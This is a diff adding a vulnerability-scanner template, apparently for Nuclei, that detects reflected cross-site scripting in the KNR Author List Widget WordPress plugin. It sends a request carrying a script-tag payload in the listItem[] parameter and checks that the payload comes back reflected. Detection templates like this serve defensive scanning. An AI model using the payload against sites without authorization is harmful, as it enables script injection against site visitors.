@@ -1,0 +1,40 @@
+id: knr-widget-xss
+name: KNR Author List Widget - Cross-site Scripting
+author: theamanrawat
+severity: medium
+description: KNR Author List Widget suffers from Cross-site Scripting (XSS) in the listItem[] parameter.
+tags:
+- xss
+- knr-author-list-widget
+- wordpress
+- wp
+- wp-plugin
+- vuln
+- nuclei
+references:
+- https://wordpress.org/plugins/knr-author-list-widget/
+info:
+  cwe-id: CWE-80
+  cvss-score: 6.1
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /wp-content/plugins/knr-author-list-widget/knrAuthorListCustomSortSave.php?listItem[]=<script>alert(document.domain)</script>
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - 'item: <script>alert(document.domain)</script>'
+    - Saved on
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
